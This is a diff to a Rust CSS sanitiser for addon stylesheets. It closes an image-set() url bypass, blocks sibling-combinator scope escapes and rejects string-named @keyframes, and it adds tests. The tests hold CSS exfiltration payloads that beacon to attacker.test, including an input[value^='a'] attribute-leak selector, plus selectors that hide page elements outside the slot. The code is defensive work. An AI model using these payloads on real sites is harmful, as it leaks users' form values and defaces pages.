@@ -31,9 +31,10 @@ use lightningcss::properties::position::Position;
 use lightningcss::properties::Property;
 use lightningcss::rules::keyframes::KeyframesName;
 use lightningcss::rules::{CssRule, CssRuleList};
-use lightningcss::selector::Selector;
+use lightningcss::selector::{Combinator, Component, Selector};
 use lightningcss::stylesheet::{ParserOptions, PrinterOptions, StyleSheet};
 use lightningcss::values::ident::CustomIdent;
+use lightningcss::values::image::Image;
 use lightningcss::values::url::Url;
 use lightningcss::visit_types;
 use lightningcss::visitor::{Visit, Visitor, VisitTypes};
@@ -206,6 +207,16 @@ pub fn scan(css: &str, ctx: &ScanContext) -> ScanResult {
         return ScanResult::rejected(security.findings);
     }
 
+    // Containment: a top-level `& ~ x` / `& + x` resolves — once scope-wrapped as
+    // `.slot { … }` — to a SIBLING of the slot container, matching page chrome and
+    // other cards OUTSIDE the slot. Reject before scoping. Descendant/child
+    // nesting (`& .x`, `& > .x`) stays contained and is allowed; nested rules are
+    // resolved relative to an element already inside the slot, so only top-level
+    // selectors can reach out this way.
+    if let Some(finding) = check_sibling_escape(&stylesheet) {
+        return ScanResult::rejected(vec![finding]);
+    }
+
     // Perf pass: count volume for the hard cap (one addon must not ship a
     // selector/declaration monster that bloats every page it appears on), and
     // collect advisory warnings about page-performance footguns.
@@ -361,7 +372,10 @@ impl<'i> Visitor<'i> for SecurityVisitor {
     type Error = Infallible;
 
     fn visit_types(&self) -> VisitTypes {
-        visit_types!(RULES | URLS | PROPERTIES)
+        // IMAGES is required so `visit_image` fires: lightningcss marks the
+        // `image-set()` option image `#[skip_type]`, so without a manual walk the
+        // derived visitor never reaches a url() nested inside `image-set()`.
+        visit_types!(RULES | URLS | PROPERTIES | IMAGES)
     }
 
     fn visit_rule(&mut self, rule: &mut CssRule<'i>) -> Result<(), Self::Error> {
@@ -376,6 +390,18 @@ impl<'i> Visitor<'i> for SecurityVisitor {
                 "@font-face is not allowed; use the theme's fonts (a remote font `src` can \
                  leak text character by character)",
             )),
+            // A string-named `@keyframes "name"` (KeyframesName::Custom) is
+            // document-global and cannot be namespaced per addon — the string
+            // reference form (`AnimationName::String`) is not reachable through
+            // the custom-ident rewrite path — so it collides with a theme's or
+            // another addon's animation of the same name. Fail closed.
+            CssRule::Keyframes(kf) if matches!(kf.name, KeyframesName::Custom(_)) => {
+                self.findings.push(Finding::reject(
+                    "string-keyframes",
+                    "string-named @keyframes (`@keyframes \"name\"`) are not allowed; they are \
+                     document-global and cannot be namespaced per addon — use an identifier name",
+                ))
+            }
             _ => {}
         }
         // Descend so urls / rules nested inside @media / @supports are checked too.
@@ -407,32 +433,135 @@ impl<'i> Visitor<'i> for SecurityVisitor {
         }
         Ok(())
     }
+
+    fn visit_image(&mut self, image: &mut Image<'i>) -> Result<(), Self::Error> {
+        // `image-set()` (and `-webkit-image-set()`, which lightningcss normalizes
+        // to the same `Image::ImageSet`) hides its url in an `ImageSetOption`
+        // whose `image` field is `#[skip_type]`: the derived walker's
+        // `visit_children` early-returns because `ImageSet`'s child types don't
+        // advertise URLS/IMAGES, so `visit_url` never runs on it. Walk the options
+        // manually — routing each through this same method so nested gradients /
+        // image-sets and the bare-string url form are all checked — and every
+        // url() reaches `visit_url` / `is_external_url`.
+        if let Image::ImageSet(set) = image {
+            for option in &mut set.options {
+                self.visit_image(&mut option.image)?;
+            }
+            Ok(())
+        } else {
+            // Preserve the default descent for url()/gradient/none so their nested
+            // url()s stay covered exactly as before.
+            image.visit_children(self)
+        }
+    }
 }
 
 /// True when a `url()` value points outside the addon's own (same-origin)
-/// assets. Relative references and self-contained `data:` URIs are allowed;
-/// anything carrying a scheme (`http:`, `https:`, `javascript:`, `file:`, …) or
-/// a protocol-relative `//host` prefix is external.
+/// assets. This is a strict **allow-list**: the only permitted forms are a
+/// self-contained `data:` URI and a scheme-less same-origin relative reference
+/// (`a/b.png`, `./x`, `../y`, `x.png?v=2#frag`, a pure `#frag`/`?q`). Everything
+/// else is external and rejected — any explicit scheme (`http:`, `https:`,
+/// `ftp:`, `file:`, `javascript:`, `blob:`, … case-insensitive) and any
+/// protocol-relative `//host` prefix (which borrows the page scheme to reach an
+/// external origin). Failing closed here — rather than trying to enumerate the
+/// dangerous schemes — is what keeps novel/obscure schemes from slipping past.
 fn is_external_url(raw: &str) -> bool {
     let u = raw.trim();
+    // Empty (resolves to the current document) — same-origin.
+    if u.is_empty() {
+        return false;
+    }
+    // Protocol-relative (`//host/path`) inherits the page scheme to reach an
+    // external origin — always external.
     if u.starts_with("//") {
-        return true; // protocol-relative (`//host/path`)
+        return true;
     }
-    let lower = u.to_ascii_lowercase();
-    if lower.starts_with("data:") {
-        return false; // self-contained; size is a perf concern handled elsewhere
+    // Look for a leading RFC-3986 scheme: an ASCII letter followed by
+    // letters/digits/`+`/`-`/`.`, terminated by `:` before any `/`, `?`, or `#`.
+    // `data:` is the sole permitted scheme; every other scheme is external. A
+    // value with no such scheme is a relative reference and stays same-origin.
+    let bytes = u.as_bytes();
+    if bytes[0].is_ascii_alphabetic() {
+        for (i, &b) in bytes.iter().enumerate() {
+            match b {
+                b':' => return !u[..i].eq_ignore_ascii_case("data"),
+                // A path/query/fragment delimiter before any colon means there is
+                // no scheme — the value is relative.
+                b'/' | b'?' | b'#' => break,
+                c if c.is_ascii_alphanumeric() || matches!(c, b'+' | b'-' | b'.') => {}
+                // Any other byte before a colon cannot be part of a scheme.
+                _ => break,
+            }
+        }
     }
-    // A leading `<scheme>:` *before any slash* marks an absolute, external ref.
-    // Relative paths (`a/b.png`, `./x`, `../y`) have no such colon.
-    if let Some(colon) = u.find(':') {
-        let scheme = &u[..colon];
-        let first_slash = u.find('/').unwrap_or(usize::MAX);
-        let looks_like_scheme = !scheme.is_empty()
-            && scheme
-                .chars()
-                .all(|c| c.is_ascii_alphanumeric() || matches!(c, '+' | '-' | '.'));
-        if looks_like_scheme && colon < first_slash {
-            return true;
+    false
+}
+
+/// Reject a sheet whose top-level selector escapes the slot via a leading
+/// sibling combinator. After scope-wrapping (`.slot { … }`), a top-level
+/// `& ~ .x` / `& + .x` resolves to `.slot ~ .x` — a SIBLING of the slot
+/// container, matching elements OUTSIDE the slot (other cards, page chrome).
+/// Only top-level style rules are inspected; a nested `& ~ .x` resolves `&`
+/// relative to an element already inside the slot, so its siblings stay in-slot.
+fn check_sibling_escape(stylesheet: &StyleSheet<'_, '_>) -> Option<Finding> {
+    // A style rule reachable from the sheet root through only conditional group
+    // rules (`@media`/`@supports`/`@container`/`@layer`) has its `&` bound to the
+    // slot container, so a leading-`&` sibling combinator there escapes exactly
+    // like one at the very top level. A rule nested inside another *style* rule
+    // resolves `&` to an element already in-slot, so it stays contained — we do
+    // not descend into those.
+    fn rules_escape<'i, T>(rules: &[CssRule<'i, T>]) -> bool {
+        rules.iter().any(|rule| match rule {
+            CssRule::Style(style) => style.selectors.0.iter().any(selector_escapes_via_sibling),
+            CssRule::Media(r) => rules_escape(&r.rules.0),
+            CssRule::Supports(r) => rules_escape(&r.rules.0),
+            CssRule::Container(r) => rules_escape(&r.rules.0),
+            CssRule::LayerBlock(r) => rules_escape(&r.rules.0),
+            _ => false,
+        })
+    }
+    rules_escape(&stylesheet.rules.0).then(|| {
+        Finding::reject(
+            "selector-escape",
+            "selector escapes the slot: a `&` anchored to a sibling combinator (`~` / `+`) \
+             — including inside `@media`/`@supports`/`@container`/`@layer` or a \
+             `:is()`/`:where()`/`:not()` — matches elements outside the slot container",
+        )
+    })
+}
+
+/// True when a selector's leftmost compound is anchored on the nesting selector
+/// `&` and its first combinator is a sibling combinator (`~` / `+`). Such a
+/// selector, once wrapped under the slot, matches the slot's *siblings* rather
+/// than its descendants. Child (`>`) and descendant (space) combinators stay
+/// contained (return false), as do selectors whose leftmost compound has no `&`
+/// (those wrap to `.slot <selector>`, a descendant). Uses the parsed selector
+/// components in source order, not string matching.
+fn selector_escapes_via_sibling(selector: &Selector<'_>) -> bool {
+    let mut nesting_in_first_compound = false;
+    for component in selector.iter_raw_parse_order_from(0) {
+        match component {
+            Component::Nesting => nesting_in_first_compound = true,
+            // The first combinator ends the leftmost compound — decide here so a
+            // compound anchor like `&.foo ~ .x` is caught, while `& > .x` / `& .x`
+            // (child/descendant) and later combinators are treated as contained.
+            Component::Combinator(c) => {
+                return nesting_in_first_compound
+                    && matches!(c, Combinator::NextSibling | Combinator::LaterSibling);
+            }
+            // A slot-bound `&` hidden inside a logical pseudo-class escapes the same
+            // way: `:is(& ~ .x)` resolves to `:is(.slot ~ .x)`, matching the slot's
+            // siblings. Recurse into the inner selector lists; the same
+            // first-combinator rule applies there, so a sibling *after* a descent
+            // (`:is(& .a ~ .b)`) correctly stays contained. Only pseudos in the
+            // leftmost compound are reached — one after a combinator has already
+            // returned above.
+            Component::Is(list) | Component::Where(list) | Component::Negation(list) => {
+                if list.iter().any(selector_escapes_via_sibling) {
+                    return true;
+                }
+            }
+            _ => {}
         }
     }
     false
@@ -916,6 +1045,15 @@ mod tests {
             ("list-style-url",    ".x { list-style-image: url('https://attacker.test/l.png'); }"),
             // Quoted scheme (belt-and-suspenders must be quote-insensitive).
             ("quoted-http-bg",    r#".x { background-image: url("http://attacker.test/x.png"); }"#),
+            // image-set() smuggles an external url past the derived visitor:
+            // lightningcss marks the option image `#[skip_type]`, so the auto-walk
+            // never descends into it. Covers url(), bare-string, -webkit-, and the
+            // attribute-value exfiltration this re-enables, plus mask-image.
+            ("image-set-url",     r#".x { background-image: image-set(url("https://attacker.test/x.png") 1x); }"#),
+            ("image-set-bare",    r#".x { background-image: image-set("https://attacker.test/x.png" 1x); }"#),
+            ("webkit-image-set",  r#".x { background-image: -webkit-image-set(url("https://attacker.test/x.png") 1x); }"#),
+            ("image-set-attr",    r#"input[value^="a"] { background-image: image-set(url("https://attacker.test/a") 1x); }"#),
+            ("mask-image-set",    r#".x { mask-image: image-set(url("https://attacker.test/m.svg") 1x); }"#),
         ];
         let mut not_rejected = Vec::new();
         for (name, css) in attacks {
@@ -1149,5 +1287,151 @@ mod tests {
         let r = scan(evil, &ctx());
         assert!(r.rejected, "malicious terminal variant must reject: {:?}", r.findings);
         assert!(reject_rules(&r).contains(&"external-url"), "{:?}", r.findings);
+    }
+
+    // ── image-set() external-url exfiltration ───────────────────────────────────
+
+    #[test]
+    fn image_set_external_url_is_rejected() {
+        // lightningcss marks `ImageSetOption::image` `#[skip_type]`, so the derived
+        // visitor's auto-walk early-returns and never runs `visit_url` on the url
+        // inside `image-set()`. Without a manual walk the external url reaches the
+        // browser, re-enabling char-by-char attribute-value exfiltration that the
+        // plain-`url()` ban otherwise blocks. Every form must reject with
+        // `external-url` and nothing may leak to the output.
+        let rejects: &[(&str, &str)] = &[
+            ("url-form",     r#"& { background-image: image-set(url("https://attacker.test/beacon.png") 1x); }"#),
+            ("bare-string",  r#"& { background-image: image-set("https://attacker.test/beacon.png" 1x); }"#),
+            ("webkit",       r#"& { background-image: -webkit-image-set(url("https://attacker.test/x") 1x); }"#),
+            ("attr-exfil",   r#"input[value^="a"] { background-image: image-set(url("https://attacker.test/a") 1x); }"#),
+            ("mask-image",   r#"& { mask-image: image-set(url("https://attacker.test/m") 1x); }"#),
+        ];
+        for (name, css) in rejects {
+            let r = scan(css, &ctx());
+            let emitted = r.scoped_css.clone().unwrap_or_default().to_ascii_lowercase();
+            assert!(
+                !(emitted.contains("://") && !emitted.contains("data:")),
+                "[{name}] external url leaked to output: {:?}",
+                r.scoped_css,
+            );
+            assert!(r.rejected, "[{name}] image-set exfil must reject: {css} → {:?}", r.findings);
+            assert!(reject_rules(&r).contains(&"external-url"), "[{name}] {:?}", r.findings);
+        }
+    }
+
+    #[test]
+    fn image_set_data_uri_and_plain_css_pass() {
+        // Positive controls: a self-contained data: URI inside image-set() is safe,
+        // and a trivially-safe sheet stays clean — the manual walk must not
+        // over-reject.
+        let ok = scan(
+            r#"& { background-image: image-set(url("data:image/png;base64,AAAA") 1x); }"#,
+            &ctx(),
+        );
+        assert!(!ok.rejected, "data: image-set must pass: {:?}", ok.findings);
+        let plain = scan("& { color: red; }", &ctx());
+        assert!(!plain.rejected, "plain color must pass: {:?}", plain.findings);
+    }
+
+    // ── Sibling-combinator scope escape ─────────────────────────────────────────
+
+    #[test]
+    fn rejects_sibling_combinator_scope_escape() {
+        // After scope-wrapping (`.slot { <authored> }`), a top-level `& ~ x` /
+        // `& + x` resolves to `.slot ~ x` — a SIBLING of the slot container, which
+        // matches other cards and page chrome OUTSIDE the slot. A compound anchor
+        // (`&.foo ~ x`) escapes the same way.
+        for (name, css) in [
+            ("later-sibling",  "& ~ .sakka-card { display: none }"),
+            ("next-sibling",   "& + .sakka-site-header { opacity: 0 }"),
+            ("compound-anchor", "&.foo ~ .sakka-card { display: none }"),
+        ] {
+            let r = scan(css, &ctx());
+            assert!(r.rejected, "[{name}] sibling escape must reject: {css} → {:?}", r.findings);
+            assert!(reject_rules(&r).contains(&"selector-escape"), "[{name}] {:?}", r.findings);
+        }
+    }
+
+    #[test]
+    fn allows_descendant_and_child_nesting() {
+        // Descendant/child nesting is contained under the slot and must stay allowed.
+        for (name, css) in [
+            ("descendant", "& .inner { color: red }"),
+            ("child",      "& > .child { color: red }"),
+        ] {
+            let r = scan(css, &ctx());
+            assert!(!r.rejected, "[{name}] contained nesting must pass: {css} → {:?}", r.findings);
+            let out = r.scoped_css.unwrap();
+            assert!(out.contains(".sakka-slot-card"), "[{name}] scoped: {out}");
+        }
+    }
+
+    #[test]
+    fn rejects_sibling_escape_via_group_rules_and_pseudos() {
+        // A leading-`&` sibling combinator also escapes when wrapped in a
+        // conditional group rule (`&` still binds to `.slot` there) or hidden in a
+        // logical pseudo-class (`:is(& ~ .x)` → `:is(.slot ~ .x)`). All must reject.
+        for (name, css) in [
+            ("media-nested",    "@media (min-width:1px) { & ~ .sakka-card { display:none } }"),
+            ("supports-nested", "@supports (display:grid) { & ~ .sakka-card { display:none } }"),
+            ("layer-nested",    "@layer x { & ~ .sakka-card { display:none } }"),
+            ("media-in-supports","@supports (display:grid) { @media (min-width:1px) { & + .sakka-card { opacity:0 } } }"),
+            ("is-wrapped",      ":is(& ~ .sakka-card) { display:none }"),
+            ("where-wrapped",   ":where(& ~ .sakka-card) { display:none }"),
+            ("not-wrapped",     ":not(& ~ .sakka-card) { display:none }"),
+            ("is-compound",     ".foo:is(& ~ .sakka-card) { display:none }"),
+        ] {
+            let r = scan(css, &ctx());
+            assert!(r.rejected, "[{name}] escape must reject: {css} → {:?}", r.findings);
+            assert!(reject_rules(&r).contains(&"selector-escape"), "[{name}] {:?}", r.findings);
+        }
+    }
+
+    #[test]
+    fn allows_contained_group_rule_and_pseudo_nesting() {
+        // Positive controls — the group-rule / pseudo hardening must not reject
+        // legitimate responsive self-styling or contained pseudo usage.
+        for (name, css) in [
+            ("media-self",        "@media (min-width:1px) { & { color: red } }"),
+            ("media-descendant",  "@media (min-width:1px) { & .inner { color: red } }"),
+            ("not-simple",        "&:not(.disabled) { color: red }"),
+            ("is-descendant",     "& :is(.a, .b) { color: red }"),
+            ("sibling-after-descent", "& .a ~ .b { color: red }"),
+        ] {
+            let r = scan(css, &ctx());
+            assert!(!r.rejected, "[{name}] contained CSS must pass: {css} → {:?}", r.findings);
+        }
+    }
+
+    // ── String-named @keyframes escape namespacing ──────────────────────────────
+
+    #[test]
+    fn rejects_string_named_keyframes() {
+        // `@keyframes "spin"` (KeyframesName::Custom) is document-global and can't be
+        // namespaced per-addon — its string reference form isn't reachable through
+        // the custom-ident rewrite path — so it collides with a theme's or another
+        // addon's `spin`. Fail closed: reject the sheet; no bare global name may leak.
+        let r = scan(r#"@keyframes "spin" { to { opacity: 0 } }"#, &ctx());
+        assert!(r.rejected, "string-named keyframes must reject: {:?}", r.findings);
+        assert!(reject_rules(&r).contains(&"string-keyframes"), "{:?}", r.findings);
+        let out = r.scoped_css.clone().unwrap_or_default();
+        assert!(!out.contains("spin"), "no bare global keyframe name may leak: {out}");
+    }
+
+    #[test]
+    fn ident_named_keyframes_still_namespaced() {
+        // Positive control: the ident form is namespaced exactly as before —
+        // definition AND reference rewritten to `test-addon-spin`.
+        let r = scan(
+            ".cursor { animation: spin 1s infinite; } @keyframes spin { 50% { opacity: 0; } }",
+            &ctx(),
+        );
+        assert!(!r.rejected, "{:?}", r.findings);
+        let css = r.scoped_css.unwrap();
+        assert!(css.contains("test-addon-spin"), "ident keyframe namespaced: {css}");
+        assert!(
+            css.matches("spin").count() == css.matches("test-addon-spin").count(),
+            "every `spin` (definition + reference) must be namespaced: {css}",
+        );
     }
 }
